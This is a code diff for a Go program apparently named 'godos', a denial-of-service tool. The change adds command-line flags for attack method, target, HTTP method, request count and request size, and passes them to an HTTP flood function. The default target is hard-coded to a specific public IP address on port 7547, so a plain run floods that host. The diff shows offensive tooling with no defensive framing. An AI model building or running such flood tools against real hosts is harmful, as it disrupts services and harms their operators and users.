@@ -1,6 +1,7 @@
 package main
 
 import (
+	"flag"
 	"fmt"
 	"os"
 
@@ -8,17 +9,18 @@ import (
 )
 
 func main() {
-	// check for command line arguments
-	if len(os.Args) <= 1 {
-		print("Usage: godos <attack type> [target] [options]")
-		os.Exit(1)
-	}
+	attackmethod := flag.String("m", "HTTP", "Attack method")
+	target := flag.String("t", "http://184.56.143.202:7547/", "Target")
+	httpmethod := flag.String("ht", "GET", "HTTP method")
+	requests := flag.Int("r", 1000, "Number of requests")
+	reqsize := flag.Int("s", 20, "Request size")
+	flag.Parse()
 
 	fmt.Println("Hello, World!")
 
 	// check for attack type
-	if os.Args[1] == "http" {
-		httpFlood.HTTPflood()
+	if *attackmethod == "HTTP" {
+		httpFlood.HTTPflood(*target, *httpmethod, *requests, *reqsize)
 	} else {
 		print("Invalid attack type")
 		os.Exit(1)
